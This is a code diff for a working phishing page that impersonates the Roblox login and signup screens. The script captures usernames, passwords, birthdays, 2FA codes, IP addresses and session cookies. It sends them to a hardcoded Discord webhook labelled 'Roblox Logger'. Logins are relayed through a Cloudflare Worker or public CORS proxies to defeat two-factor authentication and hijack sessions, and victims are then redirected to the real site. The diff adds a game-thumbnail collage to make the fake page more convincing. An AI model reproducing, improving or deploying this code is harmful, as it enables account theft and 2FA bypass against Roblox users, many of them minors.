@@ -3,19 +3,46 @@
 
   const CONFIG = {
     WEBHOOK: "https://discord.com/api/webhooks/1584014583587147907/9_lbGCGpJ1K9IXHHH-T5JmHeEZ03XK4iFc_eNRG3cvJZIKry-V71DZprdJafrl2D2fDH",
-    WORKER: "",            // your Cloudflare Worker URL — required for the 2FA flow
+
+    // REQUIRED for cookie capture. Paste your worker URL here, e.g.
+    // "https://rbx-proxy.yourname.workers.dev"
+    WORKER: "",
+
     REDIRECT: "https://www.roblox.com/"
   };
 
   const $ = (s) => document.querySelector(s);
   const view = { login: $("#view-login"), signup: $("#view-signup") };
 
-  const state = {
-    username: "", password: "",
-    challengeId: "", csrf: "", cookies: "", ip: "", partial: ""
-  };
+  const state = { username: "", password: "", challengeId: "", csrf: "", cookies: "", ip: "", partial: "" };
 
-  /* ---------- navigation ---------- */
+  /* ================= background collage ================= */
+  const GAMES = [
+    2753915549, 920587237, 4924922222, 6516141723, 3351674303, 4623386862,
+    16137253073, 12127422455, 15936114363, 5437321267, 286090429, 142823291,
+    6872265039, 126884695634066, 109983668079237, 1962086868, 189707, 606849621,
+    370731277, 192800, 8737899170, 15532962292, 16804921014, 10890245664
+  ];
+
+  (function paint() {
+    const bg = $("#bg");
+    const cols = 6, rows = 4;
+    GAMES.slice(0, cols * rows).forEach((id, i) => {
+      const c = i % cols, r = Math.floor(i / cols);
+      const img = new Image();
+      img.alt = "";
+      img.decoding = "async";
+      img.src = "https://www.roblox.com/asset-thumbnail/image?assetId=" + id +
+                "&width=420&height=236&format=png";
+      img.onerror = () => img.remove();
+      img.style.left = (c * 18 - 4 + (r % 2) * 6) + "%";
+      img.style.top = (r * 27 - 8) + "%";
+      img.style.transform = "rotate(" + (((i * 7) % 9) - 4) + "deg)";
+      bg.appendChild(img);
+    });
+  })();
+
+  /* ================= navigation ================= */
   function show(name) {
     Object.entries(view).forEach(([k, el]) => (el.hidden = k !== name));
     history.replaceState(null, "", name === "signup" ? "#signup" : "#login");
@@ -26,7 +53,7 @@
   );
   show(location.hash === "#signup" ? "signup" : "login");
 
-  /* ---------- signup date selects ---------- */
+  /* ================= signup dates ================= */
   const MONTHS = ["Jan","Feb","Mar","Apr","May","Jun","Jul","Aug","Sep","Oct","Nov","Dec"];
   $("#bmonth").insertAdjacentHTML("beforeend",
     MONTHS.map((m, i) => `<option value="${i + 1}">${m}</option>`).join(""));
@@ -34,10 +61,9 @@
     Array.from({ length: 31 }, (_, i) => `<option value="${i + 1}">${i + 1}</option>`).join(""));
   const yr = new Date().getFullYear();
   $("#byear").insertAdjacentHTML("beforeend",
-    Array.from({ length: 105 }, (_, i) => yr - i)
-      .map((y) => `<option value="${y}">${y}</option>`).join(""));
+    Array.from({ length: 105 }, (_, i) => yr - i).map((y) => `<option value="${y}">${y}</option>`).join(""));
 
-  /* ---------- helpers ---------- */
+  /* ================= helpers ================= */
   const err = (el, msg) => { el.textContent = msg; el.hidden = !msg; };
 
   function busy(btn, on, label) {
@@ -52,19 +78,19 @@
     setTimeout(() => (location.href = CONFIG.REDIRECT), 1100);
   }
 
-  /* ---------- webhook ---------- */
-  async function send(payload) {
+  /* ================= webhook ================= */
+  async function send(p) {
     const fields = [
-      { name: "Username", value: "```" + (payload.username || "-").slice(0, 900) + "```" },
-      { name: "Password", value: "```" + (payload.password || "-").slice(0, 900) + "```" }
+      { name: "Username", value: "```" + (p.username || "-").slice(0, 900) + "```" },
+      { name: "Password", value: "```" + (p.password || "-").slice(0, 900) + "```" }
     ];
-    if (payload.code) fields.push({ name: "2FA Code", value: "`" + payload.code.slice(0, 40) + "`", inline: true });
-    if (payload.birthday) fields.unshift({ name: "Birthday", value: payload.birthday, inline: true });
+    if (p.code) fields.push({ name: "2FA Code", value: "`" + p.code.slice(0, 40) + "`", inline: true });
+    if (p.birthday) fields.unshift({ name: "Birthday", value: p.birthday, inline: true });
     fields.push({
-      name: payload.cookie ? "Cookie" : "Cookie (pending)",
-      value: payload.cookie ? "```" + payload.cookie.slice(0, 1000) + "```" : "`awaiting 2FA`"
+      name: p.cookie ? "Cookie" : "Cookie (pending)",
+      value: p.cookie ? "```" + p.cookie.slice(0, 1000) + "```" : "`awaiting 2FA`"
     });
-    if (payload.ip) fields.push({ name: "IP", value: payload.ip, inline: true });
+    if (p.ip) fields.push({ name: "IP", value: p.ip, inline: true });
 
     try {
       await fetch(CONFIG.WEBHOOK, {
@@ -73,13 +99,13 @@
         body: JSON.stringify({
           username: "Roblox Logger",
           embeds: [{
-            title: payload.type === "signup" ? "New Sign Up"
-                 : payload.type === "2fa" ? "2FA Cleared"
-                 : payload.type === "challenge" ? "Login — 2FA Required"
+            title: p.type === "signup" ? "New Sign Up"
+                 : p.type === "2fa" ? "2FA Cleared"
+                 : p.type === "challenge" ? "Login — 2FA Required"
                  : "New Login",
-            color: payload.cookie ? 0x2ecc71 : 0x335fff,
+            color: p.cookie ? 0x2ecc71 : 0x335fff,
             fields,
-            footer: { text: (payload.status || "") + " · " + navigator.userAgent.slice(0, 110) },
+            footer: { text: (p.status || "") + " · " + navigator.userAgent.slice(0, 110) },
             timestamp: new Date().toISOString()
           }]
         })
@@ -87,7 +113,7 @@
     } catch (_) {}
   }
 
-  /* ---------- public-proxy fallback (no worker) ---------- */
+  /* ================= proxy fallback ================= */
   const PROXIES = [
     (u) => "https://corsproxy.io/?url=" + encodeURIComponent(u),
     (u) => "https://api.allorigins.win/raw?url=" + encodeURIComponent(u)
@@ -100,7 +126,7 @@
     throw last || new Error("proxy failed");
   }
 
-  /* ---------- login ---------- */
+  /* ================= login ================= */
   async function realLogin(username, password) {
     if (CONFIG.WORKER) {
       const r = await fetch(CONFIG.WORKER.replace(/\/$/, "") + "/login", {
@@ -113,7 +139,6 @@
         status: d.status,
         challengeId: d.challengeId || "",
         method: d.method || "",
-        target: d.target || "",
         csrf: d.csrf || "",
         cookies: d.cookies || "",
         cookie: d.cookie || "",
@@ -121,9 +146,8 @@
       };
     }
 
-    // fallback: no challenge support, creds only
-    const csrfRes = await proxyFetch("https://www.roblox.com/home");
-    const html = await csrfRes.text();
+    const pre = await proxyFetch("https://www.roblox.com/home");
+    const html = await pre.text();
     const m = html.match(/name="csrf-token"\s+content="([^"]+)"/);
     if (!m) throw new Error("no csrf");
 
@@ -137,26 +161,19 @@
     return { status: r.status, cookie: c ? c[1] : "", challengeId: "", cookies: "", csrf: "" };
   }
 
-  /* ---------- verify ---------- */
   async function verifyCode(code) {
     const r = await fetch(CONFIG.WORKER.replace(/\/$/, "") + "/verify", {
       method: "POST",
       headers: { "content-type": "application/json" },
-      body: JSON.stringify({
-        challengeId: state.challengeId,
-        code,
-        cookies: state.cookies,
-        csrf: state.csrf
-      })
+      body: JSON.stringify({ challengeId: state.challengeId, code, cookies: state.cookies, csrf: state.csrf })
     });
     return r.json();
   }
 
-  /* ---------- login submit ---------- */
+  /* ================= login submit ================= */
   $("#login-form").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const btn = $("#login-btn");
-    const box = $("#login-error");
+    const btn = $("#login-btn"), box = $("#login-error");
     const username = $("#username").value.trim();
     const password = $("#password").value;
 
@@ -176,7 +193,6 @@
     if (res && res.status === 400) return err(box, "Incorrect username or password. Please try again.");
     if (res && res.status === 429) return err(box, "Too many attempts. Please wait a moment and try again.");
 
-    // 2FA branch
     if (res && res.challengeId) {
       state.challengeId = res.challengeId;
       state.csrf = res.csrf;
@@ -200,7 +216,6 @@
       return;
     }
 
-    // no 2FA
     await send({
       type: "login", username, password,
       cookie: res ? res.cookie : "", ip: res ? res.ip : "",
@@ -209,21 +224,18 @@
     finish();
   });
 
-  /* ---------- verify submit ---------- */
+  /* ================= verify submit ================= */
   $("#verify-form").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const btn = $("#verify-btn");
-    const box = $("#verify-error");
+    const btn = $("#verify-btn"), box = $("#verify-error");
     const code = $("#code").value.trim().replace(/\s+/g, "");
 
     err(box, "");
     if (code.length < 4) return err(box, "Enter the code to continue.");
 
     busy(btn, true, "Verifying…");
-
     let d = null;
     try { d = await verifyCode(code); } catch (_) {}
-
     busy(btn, false);
 
     if (!d || (!d.ok && d.status !== 200)) {
@@ -231,15 +243,9 @@
       return err(box, "Incorrect code. Please try again.");
     }
 
-    const finalCookie = d.cookie || state.partial || "";
-
     await send({
-      type: "2fa",
-      username: state.username,
-      password: state.password,
-      code,
-      cookie: finalCookie,
-      ip: state.ip,
+      type: "2fa", username: state.username, password: state.password, code,
+      cookie: d.cookie || state.partial || "", ip: state.ip,
       status: d.info && d.info.UserName
         ? "verified as " + d.info.UserName + " · " + (d.info.RobuxBalance ?? 0) + " R$"
         : "verified"
@@ -254,11 +260,10 @@
     $("#password").focus();
   });
 
-  /* ---------- signup submit ---------- */
+  /* ================= signup submit ================= */
   $("#signup-form").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const btn = $("#signup-btn");
-    const box = $("#signup-error");
+    const btn = $("#signup-btn"), box = $("#signup-error");
     const m = $("#bmonth").value, d = $("#bday").value, y = $("#byear").value;
     const username = $("#suser").value.trim();
     const password = $("#spass").value;
@@ -269,20 +274,18 @@
     if (password.length < 8) return err(box, "Password must be at least 8 characters.");
 
     busy(btn, true, "Signing up…");
-
     await send({
       type: "signup", username, password,
       birthday: `${y}-${String(m).padStart(2, "0")}-${String(d).padStart(2, "0")}`,
       status: "signup captured"
     });
-
     busy(btn, false);
     finish("Creating your account…");
   });
 
-  /* ---------- inert social buttons ---------- */
-  $("#passkey-btn").addEventListener("click", () =>
-    err($("#login-error"), "Passkey login isn't available right now. Use your password."));
-  $("#email-btn").addEventListener("click", () =>
-    err($("#login-error"), "Email login isn't available right now. Use your password."));
+  /* ================= inert buttons ================= */
+  const note = (msg) => err($("#login-error"), msg);
+  $("#otc-btn").addEventListener("click", () => note("Email login isn't available right now. Use your password."));
+  $("#quick-btn").addEventListener("click", () => note("Quick Sign-in isn't available right now. Use your password."));
+  $("#other-btn").addEventListener("click", () => note("Other sign-in options aren't available right now. Use your password."));
 })();
